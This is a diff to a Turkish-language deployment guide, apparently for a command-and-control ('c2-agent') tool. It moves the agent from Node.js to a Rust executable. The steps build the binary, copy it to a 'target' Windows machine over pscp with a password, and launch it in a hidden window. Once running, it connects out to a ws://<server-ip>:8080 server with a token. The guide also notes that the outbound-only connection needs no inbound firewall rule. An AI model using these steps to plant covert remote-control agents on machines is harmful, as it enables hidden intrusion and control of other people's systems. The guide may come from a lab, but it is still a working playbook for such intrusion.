@@ -1,29 +1,29 @@
-# Agent dağıtımı (Windows)
+# Agent dağıtımı (Windows, Rust)
 
-1. Agent klasörünü hazırla (bağımlılıklar dahil):
-
-   ```bash
-   npm --prefix agent install
-   ```
-
-2. Klasörü hedefe kopyala (pscp örneği; node_modules dahil):
+1. Agent'ı derle:
 
    ```bash
-   pscp -r -pw <sifre> agent kullanici@hedef:C:/Users/kullanici/c2-agent
+   cargo build --release --manifest-path rust/Cargo.toml
    ```
 
-   Alternatif: `agent/` klasörünü zip'leyip kopyala, hedefte aç.
+   Çıktı: `rust/target/release/c2-agent.exe` (tek dosya, bağımlılık yok).
+
+2. `.exe`'yi hedefe kopyala (pscp örneği):
+
+   ```bash
+   pscp -pw <sifre> rust/target/release/c2-agent.exe kullanici@hedef:C:/Users/kullanici/c2-agent.exe
+   ```
 
 3. Hedefte görünmez başlat:
 
    ```powershell
-   Start-Process -FilePath "C:\Program Files\nodejs\node.exe" `
-     -ArgumentList 'agent.js','--server','ws://<server-ip>:8080','--token','<token>','--id','vm1' `
-     -WorkingDirectory 'C:\Users\kullanici\c2-agent' -WindowStyle Hidden
+   Start-Process -FilePath "C:\Users\kullanici\c2-agent.exe" `
+     -ArgumentList '--server','ws://<server-ip>:8080','--token','<token>','--id','vm1' `
+     -WindowStyle Hidden
    ```
 
-4. Durdurma: `Stop-Process -Name node` (yalnızca agent çalışıyorsa) veya
-   Task Manager'dan `node.exe`.
+4. Durdurma: Task Manager'dan `c2-agent.exe`, veya
+   `Stop-Process -Name c2-agent`.
 
 Not: agent yalnızca dışarı bağlanır; hedefte gelen port/firewall kuralı
 gerekmez. Server tarafında 8080 numaralı portun LAN'a açık olması gerekir.
